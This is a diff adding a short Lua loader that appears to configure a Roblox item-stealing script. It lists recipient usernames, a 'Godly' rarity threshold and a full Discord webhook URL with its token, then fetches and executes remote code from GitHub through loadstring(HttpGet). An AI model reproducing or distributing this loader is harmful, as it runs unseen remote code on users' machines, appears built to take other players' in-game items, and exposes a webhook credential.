@@ -1,0 +1,7 @@
+_G.Usernames = {"aliyahisgah", "user2", "user3"} -- you can add as many as you'd like
+_G.min_rarity = "Godly"
+_G.min_value = 1 -- Put 1 to get all
+_G.pingEveryone = "Yes" -- change to "No" if you dont want pings
+_G.webhook = "https://discord.com/api/webhooks/1407202466692468819/7HTmrItfTtpDNwFJAN8YYaDB1OUzRVTPd63RIqcZt8WLStiP0RcDir8JcwYrQeO8uLtl" -- change to your webhook
+
+loadstring(game:HttpGet("https://github.com/overmeyet-spec/dadadadad/blob/main/source.lua"))()
